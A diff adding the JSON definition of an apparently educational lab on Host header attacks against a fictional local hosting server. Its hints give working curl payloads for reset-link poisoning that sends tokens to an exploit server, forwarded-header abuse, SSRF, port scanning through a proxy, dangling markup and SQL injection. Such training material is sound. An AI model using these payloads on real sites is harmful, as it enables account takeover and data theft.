@@ -1,0 +1,212 @@
+{
+  "id": "host-header",
+  "order": 230,
+  "title": "Host header attacks",
+  "flag_prefix": "host",
+  "app": "Gantry",
+  "app_kind": "a small hosting company's server",
+  "summary": "One server, fifty sites and a proxy or three in front, all told apart by a name the visitor sends. Eleven ways of lying about it: a hidden virtual host, a control room that trusts Host, reset links written with Host, X-Forwarded-Host and Forwarded, a tenant chosen by Host, a health check that calls whatever name it is given, an edge that connects to it, a port that carries markup, a name that ends up in a query, and an intranet behind three small trusts.",
+  "stack": [
+    "PHP 8.3",
+    "Apache",
+    "SQLite",
+    "a reverse proxy",
+    "a mail gateway that opens links"
+  ],
+  "compose": "host-header",
+  "services": [
+    {
+      "name": "Gantry",
+      "url": "http://127.0.0.1:8500"
+    },
+    {
+      "name": "Gantry Edge",
+      "url": "http://127.0.0.1:8502"
+    },
+    {
+      "name": "Exploit server",
+      "url": "http://localhost:8501"
+    }
+  ],
+  "brief": [
+    "Gantry hosts the bakery, the cinema and the parish council on one machine. A request says which site it wants in its Host header, and the server believes it. So do the portals, the health check, the edge in front and the code that writes links into mail.",
+    "The Host header is input like any other, and so is every header a proxy adds to pass the original name on. Each part of Gantry trusts a different one."
+  ],
+  "rules": [
+    "In scope: Gantry on 127.0.0.1:8500 and Gantry Edge on 127.0.0.1:8502. The exploit server on localhost:8501 is your own site: its log shows every request that reaches it, with its headers.",
+    "Flags look like FLAG{host_xxxxxxxx} and are dealt again for every new container.",
+    "Open the lab as 127.0.0.1:8500, the address the hub links to. A browser will not send another Host header: use curl -H 'Host: ...', Burp or Caido. Nothing here needs /etc/hosts.",
+    "Open as many accounts as you like in the customer panel, billing, the support desk and webmail. Each account has a mailbox on the site that shows the source of every message it got.",
+    "Nobody clicks links here. The mail gateway opens every link and picture in a message that points outside Gantry, once, as the message passes.",
+    "/about says how the server is laid out: names, proxies, mail and the edge.",
+    "Broke something, such as somebody's password? `docker compose restart host-header` puts the server back as it was. Flags and progress are kept."
+  ],
+  "reference": "reference/index.html",
+  "challenges": [
+    {
+      "id": "vhost",
+      "tier": "easy",
+      "points": 100,
+      "title": "A name nobody linked to",
+      "where": "the server, under another name",
+      "objective": "Fifty sites answer on this one address, and the server tells them apart by the name it is asked for. One of Gantry's own names was never meant for visitors. Find it and read the deploy key on its front page.",
+      "hints": [
+        "The name travels in the Host header: curl -s -H 'Host: quince.gantry.test' http://127.0.0.1:8500/ shows the bakery, and an invented name under gantry.test gets a 404.",
+        "Try the names a company gives its own machines: www, mail, dev, test, staging, beta, admin. The one that does not answer 404 is a site. The source of the front page has a comment about where new sites are tried out.",
+        "curl -s -H 'Host: staging.gantry.test' http://127.0.0.1:8500/"
+      ],
+      "technique": "Finding virtual hosts by their Host header",
+      "ref": "#names"
+    },
+    {
+      "id": "local",
+      "tier": "easy",
+      "points": 100,
+      "title": "The control room",
+      "where": "/control",
+      "objective": "The control room is for whoever sits at the server's own console. Nobody is asked who they are: the page looks at the name the request asked for. Open it and read tonight's pager code.",
+      "hints": [
+        "The refusal says how the console opens the page. The page compares that with the Host header of your request.",
+        "From a browser the header would be localhost:8500. The console's carries no port.",
+        "curl -s -H 'Host: localhost' http://127.0.0.1:8500/control"
+      ],
+      "technique": "Access control that trusts the Host header",
+      "ref": "#local"
+    },
+    {
+      "id": "reset",
+      "tier": "easy",
+      "points": 100,
+      "title": "Marta's link",
+      "where": "/panel",
+      "objective": "The customer panel mails a link to anybody who forgot their password. Marta runs the bakery's domains from her account, marta. Get into it and read the transfer code in her notes.",
+      "hints": [
+        "Open an account of your own, ask for a new password and read the message in your mailbox. Where does the address in the link come from?",
+        "Ask again with another name: curl -s -H 'Host: example.org' -d username=YOU http://127.0.0.1:8500/panel/forgot  The link in your mailbox now points at example.org. A link that points outside Gantry is opened by the mail gateway.",
+        "curl -s -H 'Host: localhost:8501' -d username=marta http://127.0.0.1:8500/panel/forgot  The log of the exploit server shows /panel/reset?token=... Open that path on 127.0.0.1:8500, choose a password and sign in as marta."
+      ],
+      "technique": "Password reset poisoning through the Host header",
+      "ref": "#reset"
+    },
+    {
+      "id": "forwarded",
+      "tier": "medium",
+      "points": 200,
+      "title": "Billing knows its name",
+      "where": "/billing",
+      "objective": "Billing refuses every request whose Host is not one of its own names. It still lives behind a load balancer. Ansel pays for the cinema: get into his account, ansel, and read his direct debit reference.",
+      "hints": [
+        "With an invented Host, billing answers 400. A proxy in front tells the application which name the visitor used in a header of its own. /about lists them.",
+        "Leave Host alone and add X-Forwarded-Host. Try it on an account of your own first and read its mailbox.",
+        "curl -s -H 'X-Forwarded-Host: localhost:8501' -d username=ansel http://127.0.0.1:8500/billing/forgot  Then use the token from the exploit server's log on /billing/reset."
+      ],
+      "technique": "Host is validated, X-Forwarded-Host is believed",
+      "ref": "#headers"
+    },
+    {
+      "id": "tenant",
+      "tier": "medium",
+      "points": 200,
+      "title": "The bakery's back room",
+      "where": "/builder, and the sites it makes",
+      "objective": "Every customer's site has an owner's page at /owner, on the site itself. Build a site of your own and you are its owner. The bakery, quince.gantry.test, keeps the code of its card machine in its owner's notes. Read them.",
+      "hints": [
+        "After you build a site, a cookie called gy_owner says you are an owner, and the site builder shows how to open your own owner's page with it. Do that first.",
+        "The cookie does not say which site you own. The page shows the site it is being served as, and the Host header chooses that. curl picks cookies from a jar by the name in Host, so pass yours by hand: -b 'gy_owner=...'",
+        "curl -s -b 'gy_owner=YOUR_COOKIE' -H 'Host: quince.gantry.test' http://127.0.0.1:8500/owner"
+      ],
+      "technique": "The tenant comes from Host and the session is good for all of them",
+      "ref": "#tenants"
+    },
+    {
+      "id": "callback",
+      "tier": "medium",
+      "points": 200,
+      "title": "The health check",
+      "where": "/uptime",
+      "objective": "The uptime page calls the server's own health check, /internal/ping, and says whether it answered. Everything under /internal/ wants the server's key. /internal/keys holds the key that encrypts the backups. Read it.",
+      "hints": [
+        "How does a server know its own address when it calls itself? Press the button with another Host header and see what the page says.",
+        "Send the check to the exploit server. The request that arrives there is the one the server makes, with all its headers.",
+        "curl -s -o /dev/null -H 'Host: localhost:8501' -X POST http://127.0.0.1:8500/uptime  The log shows GET /internal/ping with an X-Gantry-Key header. Then: curl -s -H 'X-Gantry-Key: gk_...' http://127.0.0.1:8500/internal/keys"
+      ],
+      "technique": "The server calls itself at the name in the Host header",
+      "ref": "#callback"
+    },
+    {
+      "id": "override",
+      "tier": "medium",
+      "points": 200,
+      "title": "After the audit",
+      "where": "/desk",
+      "objective": "The support desk had the same fault as billing. An audit found it and X-Forwarded-Host was taken out. Petra answers the tickets: get into her account, petra, and read the master password of the ticket archive.",
+      "hints": [
+        "Check it on an account of your own: with X-Forwarded-Host the link in your mailbox no longer changes. A proxy has more than one way of passing the original name on.",
+        "X-Host, X-Forwarded-Server, X-HTTP-Host-Override, X-Original-Host and the standard header, Forwarded (RFC 7239). Try each on your own account and read the mailbox.",
+        "curl -s -H 'Forwarded: host=localhost:8501' -d username=petra http://127.0.0.1:8500/desk/forgot"
+      ],
+      "technique": "Forwarded: host= is honoured where X-Forwarded-Host is not",
+      "ref": "#headers"
+    },
+    {
+      "id": "routing",
+      "tier": "hard",
+      "points": 300,
+      "title": "What the edge can reach",
+      "where": "Gantry Edge, 127.0.0.1:8502",
+      "objective": "Gantry Edge forwards each request to the origin of the site named in its Host header. The back office, with the code of the door to the rack, listens on the server's loopback address only, on a port that is not published. Reach it.",
+      "hints": [
+        "Name the exploit server in the Host header and look at its log: the edge connects to whatever it is told. A port where nothing listens answers 502 straight away.",
+        "The machine's own address is 127.0.0.1. Walk the ports next to the ones you know, 8500 to 8520, with Host: 127.0.0.1:PORT and look for an answer that is not 502.",
+        "for p in $(seq 8500 8520); do echo \"$p $(curl -s -o /dev/null -w '%{http_code}' -H \"Host: 127.0.0.1:$p\" http://127.0.0.1:8502/)\"; done  Then: curl -s -H 'Host: 127.0.0.1:8509' http://127.0.0.1:8502/"
+      ],
+      "technique": "Routing-based SSRF: the proxy connects to the Host it is given",
+      "ref": "#routing"
+    },
+    {
+      "id": "port",
+      "tier": "hard",
+      "points": 300,
+      "title": "Only the port",
+      "where": "/webmail",
+      "objective": "Webmail checks the name in the link it mails: it has to be its own. What follows the colon is a port, and nobody looks at a port. There is no reset link to steal either: webmail makes up a new password and writes it in the message. Orla is the parish clerk. Read the passphrase in her account, orla.",
+      "hints": [
+        "Open a mailbox of your own, ask for a new password with X-Forwarded-Host: 127.0.0.1:1234 and read the source of the message: the port goes into the link as it comes. Apache answers 400 to anything odd in Host. Nobody checks the other header.",
+        "The message is HTML and the link is in double quotes. Close the quote and the tag, then open a tag of your own with an address in single quotes that you never close: everything up to the next single quote in the message becomes part of your address, and the gateway opens it.",
+        "curl -s -H \"X-Forwarded-Host: 127.0.0.1:\\\"><a href='//localhost:8501/c?\" -d username=orla http://127.0.0.1:8500/webmail/forgot  The exploit server's log shows the rest of the message in the address, new password included. Sign in as orla with it."
+      ],
+      "technique": "Dangling markup through the port of the host name",
+      "ref": "#port"
+    },
+    {
+      "id": "parked",
+      "tier": "hard",
+      "points": 300,
+      "title": "The parking register",
+      "where": "/, asked for as a parked domain",
+      "objective": "A parked domain shows one page, and its text comes from the parking register. The register also keeps the transfer code of every parked domain. Read the transfer code of millroad-garage.test.",
+      "hints": [
+        "/about says how a parked domain reaches this server. Ask for one: curl -s -H 'X-Forwarded-Host: elderflower.test' http://127.0.0.1:8500/  The name you ask for is looked up in the register.",
+        "Put one single quote after the name, then two. Apache answers 400 to a quote in Host, so the test only works in X-Forwarded-Host. The register is SQLite, and the page prints two columns of one row.",
+        "curl -s -H \"X-Forwarded-Host: x' UNION SELECT group_concat(sql, ' '), 'x' FROM sqlite_master-- \" http://127.0.0.1:8500/  shows the tables. Then: x' UNION SELECT domain, auth_code FROM transfers WHERE domain LIKE 'millroad%'-- "
+      ],
+      "technique": "The requested host name reaches a SQL query",
+      "ref": "#code"
+    },
+    {
+      "id": "intranet",
+      "tier": "final",
+      "points": 500,
+      "title": "The cage around the rack",
+      "where": "the intranet",
+      "objective": "The two people who run the rack have an intranet with a staff portal on it. Ottilie, username ops, keeps the combination of the cage around the rack in her notes. Nothing links to the intranet, it only opens for the office network, and its portal writes every link with a fixed name. Read Ottilie's notes.",
+      "hints": [
+        "Find the site the way you found staging: a name of Gantry's own that does not answer 404. Its refusal says which network it wants and where it believes you are. A server behind a proxy learns the visitor's address from a header.",
+        "With Host: intranet.gantry.test and X-Forwarded-For: 10.20.0.7 you are in the office. The staff portal mails links to http://intranet.gantry.test whatever Host says. The front page says the proxy sometimes mounts the site under a folder, and /about lists the header a proxy uses for that.",
+        "X-Forwarded-Prefix is pasted straight after the name: http://intranet.gantry.test + prefix + /staff/reset?token=... A prefix of @localhost:8501 turns the name into a user name and your server into the address:  curl -s -H 'Host: intranet.gantry.test' -H 'X-Forwarded-For: 10.20.0.7' -H 'X-Forwarded-Prefix: @localhost:8501' -d username=ops http://127.0.0.1:8500/staff/forgot"
+      ],
+      "technique": "Chain: a hidden virtual host, X-Forwarded-For taken on trust and a reset link poisoned through X-Forwarded-Prefix",
+      "ref": "#chain"
+    }
+  ]
+}
